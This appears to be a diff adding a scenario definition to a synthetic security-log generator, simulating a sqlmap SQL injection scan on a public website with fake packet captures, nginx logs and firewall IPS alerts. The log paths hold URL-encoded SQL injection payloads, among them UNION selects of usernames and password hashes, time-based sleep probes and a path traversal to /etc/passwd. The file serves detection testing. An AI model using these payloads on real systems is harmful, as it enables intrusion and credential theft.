@@ -1,0 +1,36 @@
+name: web_sqli_scan
+description: sqlmap against the public website - SQLi probes, IPS hits, 500 errors, then a successful dump
+mitre: [T1595.002, T1190]
+severity: high
+weight: 2
+entities:
+  attacker_ip: "{{ ext_ip() }}"
+  web: "{{ pick_host('web_server') }}"
+  ua: "sqlmap/1.8.11#stable (https://sqlmap.org)"
+steps:
+  - pcap:
+      - {kind: http, src: "{{ attacker_ip }}", dst: "{{ web.ip }}", host: "{{ inv.public_domain }}", uri: "/products?id=1%27%20AND%201%3D1%20UNION%20SELECT%20NULL%2Cusername%2Cpassword%20FROM%20users--", ua: "{{ ua }}", status: 500}
+      - {kind: http, src: "{{ attacker_ip }}", dst: "{{ web.ip }}", host: "{{ inv.public_domain }}", uri: "/products?id=1%20AND%20SLEEP(5)", ua: "{{ ua }}", status: 200}
+      - {kind: http, src: "{{ attacker_ip }}", dst: "{{ web.ip }}", host: "{{ inv.public_domain }}", uri: "/../../../../etc/passwd", ua: "{{ ua }}", status: 404}
+  - parallel:
+      - source: nginx
+        template: access
+        count: {min: 60, max: 150}
+        every: {min: 0.1, max: 0.6}
+        vars:
+          web: "{{ web }}"
+          client_ip: "{{ attacker_ip }}"
+          ua: "{{ ua }}"
+          referrer: "-"
+          path: "{{ choice(['/products?id=1', '/products?id=1%27', '/products?id=1%22', '/products?id=1%20AND%201%3D1', '/products?id=1%20AND%201%3D2', '/products?id=1%20ORDER%20BY%2010--', '/products?id=1%27%20UNION%20ALL%20SELECT%20NULL%2CNULL%2CNULL--', '/products?id=1%3BSELECT%20PG_SLEEP(5)--', '/products?id=1%20AND%20(SELECT%201%20FROM%20(SELECT(SLEEP(5)))a)', '/api/v1/search?q=widget%27%20OR%20%271%27%3D%271']) }}"
+          status: "{{ weighted({200: 50, 500: 35, 404: 10, 403: 5}) }}"
+      - source: fortigate
+        template: ips_attack
+        count: {min: 5, max: 12}
+        every: {min: 2, max: 8}
+        vars: {src_ip: "{{ attacker_ip }}", dst_ip: "{{ web.ip }}", attack: SQL.Injection.Bypass.Login, attackid: 15621, severity: high, action: detected, service: HTTP, dst_port: 80, hostname: "{{ inv.public_domain }}", url: /products, direction: outgoing}
+  - source: nginx
+    template: access
+    count: 5
+    every: 1
+    vars: {web: "{{ web }}", client_ip: "{{ attacker_ip }}", ua: "{{ ua }}", referrer: "-", path: "/products?id=-4831%27%20UNION%20ALL%20SELECT%20CONCAT(0x716b7a7171,username,0x3a,password_hash,0x7178627a71),NULL,NULL%20FROM%20users--", status: 200, bytes: "{{ randint(40000, 90000) }}"}
